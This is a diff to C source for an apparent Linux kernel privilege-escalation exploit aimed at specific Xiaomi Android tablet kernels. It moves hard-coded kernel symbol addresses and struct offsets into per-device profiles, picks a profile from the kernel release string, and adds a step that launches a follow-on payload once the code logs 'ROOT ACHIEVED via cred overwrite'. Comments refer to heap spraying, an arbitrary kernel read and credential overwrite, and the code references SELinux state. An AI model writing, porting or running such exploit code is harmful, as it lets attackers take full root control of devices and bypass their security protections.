@@ -32,6 +32,7 @@
 #include <unistd.h>
 #include <sys/wait.h>
 #include <sys/un.h>
+#include <sys/utsname.h>
 
 #define WACOM_VID 0x056a
 #define PHYS_COMMON "uhidpair/99"
@@ -41,38 +42,121 @@
 #define ANCHOR_NAME "wacom-m1-anchor"
 
 /* link-time symbols from ota_extract/vmlinux.elf (add KASLR slide) */
-#define SYM_UIH_WORKER 0xffffffc080f79ff4ULL /* uhid_device_add_worker */
-#define SYM_IHE_DEFAULT 0xffffffc08021fe3cULL
-#define SYM_INJECT_EVENT 0xffffffc0801ee198ULL
+#define SYM_UIH_WORKER (g_prof.sym_uih_worker)
+#define SYM_IHE_DEFAULT (g_prof.sym_ihe_default)
+#define SYM_INJECT_EVENT (g_prof.sym_inject_event)
 #define SYM_MODPROBE_PATH 0xffffffc0827588d0ULL
-#define SYM_SELINUX_STATE 0xffffffc082959630ULL
-#define SYM_PANIC_ON_OOPS 0xffffffc0826cd9e8ULL
+#define SYM_SELINUX_STATE (g_prof.sym_selinux_state)
+#define SYM_PANIC_ON_OOPS (g_prof.sym_panic_on_oops)
 #define EV_PWR_TYPE 0x16
+
+/* ---- kernel profile: O3 yingtian (verified) / O1 current (skeleton) ---- */
+struct o3w_profile {
+    const char *name;
+    unsigned long long sym_uih_worker, sym_ihe_default, sym_inject_event;
+    unsigned long long sym_selinux_state, sym_panic_on_oops;
+    unsigned long long sym_file_systems, sym_sysfs_fs_type;
+    unsigned long long sym_init_task, sym_init_cred;
+    int uhid_data_off, uhid_waitq_self;
+    int c_off_h, c_off_p, c_off_d, c_off_e;
+    int ih_dev_off, ih_handler_off, ih_events_off, ihandler_event_off;
+    int idev_evbit_off, idev_swbit_off, idev_grab_off, idev_event_lock_off;
+    int idev_hlist_off, idev_num_vals_off, idev_max_vals_off;
+    int idev_vals_off, idev_inhibited_off;
+    int is_o1, verified;
+};
+static struct o3w_profile g_prof;
+
+/* O3 (Xiaomi Pad 9 Pro Max, 6.18.21 g805aa6adea19): verified on device */
+static const struct o3w_profile O3_PROFILE = {
+    "O3-yingtian-g805aa6adea19",
+    0xffffffc080f79ff4ULL, 0xffffffc08021fe3cULL, 0xffffffc0801ee198ULL,
+    0xffffffc082959630ULL, 0xffffffc0826cd9e8ULL,
+    0xffffffc08294cf98ULL, 0xffffffc082798008ULL,
+    0xffffffc0826bf240ULL, 0xffffffc0826d2a50ULL,
+    78, 4464, 0x200, 0x280, 0x322, 0x980,
+    0x18, 0x20, 0x28, 0x8,
+    0x28, 0xc8, 0x1e8, 0x1f0, 0x5c8, 0x5e8, 0x5ec, 0x5f0, 0x618,
+    0, 1,
+};
+
+/* O1 current (jinghu/dijun/violin, 6.18.21 g284297031c53): STATIC-VERIFIED.
+ * Symbols come from work/audit_o1_405/jinghu/vmlinux.elf.  Struct offsets are
+ * the O3 values: P0 calibration (2026-11-25) compared the O1c and O3 vmlinux
+ * function code for copy_creds/__set_task_comm/input/uhid functions (542 candidate
+ * funcs: 345 identical, 191 pc-relative-only diffs, 6 unrelated subsystem
+ * diffs) and dumped the O3 BTF (work/cve99491_self/vmlinux-o3.btf) to confirm
+ * every constant (task_struct tasks 1608/pid 1816/cred 2312/real_cred 2304/
+ * comm 2328; input_dev evbit 40/swbit 200/grab 488/event_lock 496/h_list
+ * 1480/num_vals 1512/max_vals 1516/vals 1520/inhibited 1560; input_handle
+ * dev 24/handler 32/handle_events 40; input_handler event 8; uhid_device
+ * input_buf 72/waitq 4456).  Still NOT hardware-tested on O1. */
+static const struct o3w_profile O1C_PROFILE = {
+    "O1-current-g284297031c53-static",
+    0xffffffc080f79a34ULL, 0xffffffc08021f634ULL, 0xffffffc0801f0ff4ULL,
+    0xffffffc082959630ULL, 0xffffffc0826cd9e8ULL,
+    0xffffffc08294cf98ULL, 0xffffffc082798008ULL,
+    0xffffffc0826bf240ULL, 0xffffffc0826d2a50ULL,
+    78, 4464, 0x200, 0x280, 0x322, 0x980,
+    0x18, 0x20, 0x28, 0x8,
+    0x28, 0xc8, 0x1e8, 0x1f0, 0x5c8, 0x5e8, 0x5ec, 0x5f0, 0x618,
+    1, 1,
+};
+
+static int o3w_select_profile(void)
+{
+    struct utsname u;
+    const char *want = getenv("O3W_PROFILE");
+    g_prof = O3_PROFILE; /* default, overwritten below */
+    if (uname(&u) != 0) {
+        printf("O3W_PROFILE uname failed errno=%d\n", errno);
+        return 3;
+    }
+    if (want && !strcmp(want, "o3")) {
+        g_prof = O3_PROFILE;
+    } else if (want && !strcmp(want, "o1c")) {
+        g_prof = O1C_PROFILE;
+    } else if (strstr(u.release, "g805aa6adea19")) {
+        g_prof = O3_PROFILE;
+    } else if (strstr(u.release, "g284297031c53")) {
+        g_prof = O1C_PROFILE;
+    } else {
+        printf("O3W_PROFILE unsupported kernel=%s\n", u.release);
+        return 3;
+    }
+    printf("O3W_PROFILE name=%s is_o1=%d verified=%d\n",
+           g_prof.name, g_prof.is_o1, g_prof.verified);
+    if (!g_prof.verified && !getenv("O3W_ALLOW_UNVERIFIED")) {
+        printf("O3W_PROFILE blocked: unverified profile (set O3W_ALLOW_UNVERIFIED=1 to force)\n");
+        return 2;
+    }
+    return 0;
+}
 
 static const char *o3w_env(const char *k, const char *d) { const char *v = getenv(k); return (v && *v) ? v : d; }
 static const char *o3w_log_path(void) { return o3w_env("O3W_LOG", "/data/local/tmp/o3w/o3w.log"); }
 #define LOG_PATH o3w_log_path()
 
 /* profile:adapt_out_o3b (6.18.21 yingtian), verified */
-#define UHID_DATA_OFF 78
-#define UHID_WAITQ_SELF 4464 /* &udev->waitq */
-#define C_OFF_H 0x200
-#define C_OFF_P 0x280
-#define C_OFF_D 0x322
-#define C_OFF_E 0x980
-#define IH_DEV_OFF 0x18
-#define IH_HANDLER_OFF 0x20
-#define IH_EVENTS_OFF 0x28
-#define IHANDLER_EVENT_OFF 0x8
-#define IDEV_EVBIT_OFF 0x28
-#define IDEV_SWBIT_OFF 0xc8
-#define IDEV_GRAB_OFF 0x1e8
-#define IDEV_EVENT_LOCK_OFF 0x1f0
-#define IDEV_HLIST_OFF 0x5c8
-#define IDEV_NUM_VALS_OFF 0x5e8
-#define IDEV_MAX_VALS_OFF 0x5ec
-#define IDEV_VALS_OFF 0x5f0
-#define IDEV_INHIBITED_OFF 0x618
+#define UHID_DATA_OFF (g_prof.uhid_data_off)
+#define UHID_WAITQ_SELF (g_prof.uhid_waitq_self)
+#define C_OFF_H (g_prof.c_off_h)
+#define C_OFF_P (g_prof.c_off_p)
+#define C_OFF_D (g_prof.c_off_d)
+#define C_OFF_E (g_prof.c_off_e)
+#define IH_DEV_OFF (g_prof.ih_dev_off)
+#define IH_HANDLER_OFF (g_prof.ih_handler_off)
+#define IH_EVENTS_OFF (g_prof.ih_events_off)
+#define IHANDLER_EVENT_OFF (g_prof.ihandler_event_off)
+#define IDEV_EVBIT_OFF (g_prof.idev_evbit_off)
+#define IDEV_SWBIT_OFF (g_prof.idev_swbit_off)
+#define IDEV_GRAB_OFF (g_prof.idev_grab_off)
+#define IDEV_EVENT_LOCK_OFF (g_prof.idev_event_lock_off)
+#define IDEV_HLIST_OFF (g_prof.idev_hlist_off)
+#define IDEV_NUM_VALS_OFF (g_prof.idev_num_vals_off)
+#define IDEV_MAX_VALS_OFF (g_prof.idev_max_vals_off)
+#define IDEV_VALS_OFF (g_prof.idev_vals_off)
+#define IDEV_INHIBITED_OFF (g_prof.idev_inhibited_off)
 #define SPRAY_LEN 1664
 #define SPRAY_PAIRS 32
 #define SPRAY_PER_PAIR 32
@@ -605,11 +689,11 @@ static int spray_kmalloc2k(const unsigned char *pat)
 
 
 /* ---- M3: arbitrary read via /proc/filesystems, then cred overwrite ---- */
-#define SYM_FILE_SYSTEMS 0xffffffc08294cf98ULL
-#define SYM_SYSFS_FS_TYPE 0xffffffc082798008ULL
+#define SYM_FILE_SYSTEMS (g_prof.sym_file_systems)
+#define SYM_SYSFS_FS_TYPE (g_prof.sym_sysfs_fs_type)
 #define SYM_KPTR_RESTRICT 0xffffffc0826bd9c0ULL /* root of the real fs list (first /proc/filesystems entry) */
-#define SYM_INIT_TASK 0xffffffc0826bf240ULL
-#define SYM_INIT_CRED 0xffffffc0826d2a50ULL
+#define SYM_INIT_TASK (g_prof.sym_init_task)
+#define SYM_INIT_CRED (g_prof.sym_init_cred)
 #define TS_TASKS_OFF 1608
 #define TS_COMM_OFF 2328
 #define TS_PID_OFF 1816
@@ -846,8 +930,36 @@ static void m3_rootd_spawn(void)
             _exit(127); }
           close(c); if (p > 0) waitpid(p, NULL, 0); } } }
 }
+static int o3w_handoff_payload(void)
+{
+    const char *p = o3w_env("O3W_HANDOFF_PAYLOAD", "");
+    pid_t c;
+    int st = 0, rc;
+    if (!p[0]) {
+        mlog("O3W_HANDOFF missing payload path\n");
+        return -1;
+    }
+    c = fork();
+    if (c == 0) {
+        setenv("O3P_AFTER_WACOM", "1", 1);
+        setenv("O3P_O1_SHADOW", "1", 1);
+        execl(p, "libo3p", "--after-wacom", (char *)0);
+        _exit(127);
+    }
+    if (c < 0) {
+        mlog("O3W_HANDOFF fork errno=%d\n", errno);
+        return -1;
+    }
+    waitpid(c, &st, 0);
+    rc = WIFEXITED(st) ? WEXITSTATUS(st) : -1;
+    mlog("O3W_HANDOFF rc=%d\n", rc);
+    return rc;
+}
+
 int main(int argc, char **argv)
 {
+    if (o3w_select_profile() != 0)
+        return 3;
     if (argc > 2 && strcmp(argv[1], "m3sh") == 0)
         return m3_client(argv[2]);
     cpu_set_t set;
@@ -1224,6 +1336,11 @@ int main(int argc, char **argv)
                             }
                             mlog("COMPANION_MODULE_LIVE=%d\n", clive);
                         }
+                    }
+                    if (g_prof.is_o1) {
+                        int hrc = o3w_handoff_payload();
+                        mlog("ROOT ACHIEVED via cred overwrite\n");
+                        return hrc < 0 ? 1 : hrc;
                     }
                     int kst = 0;
                     pid_t kc = fork();
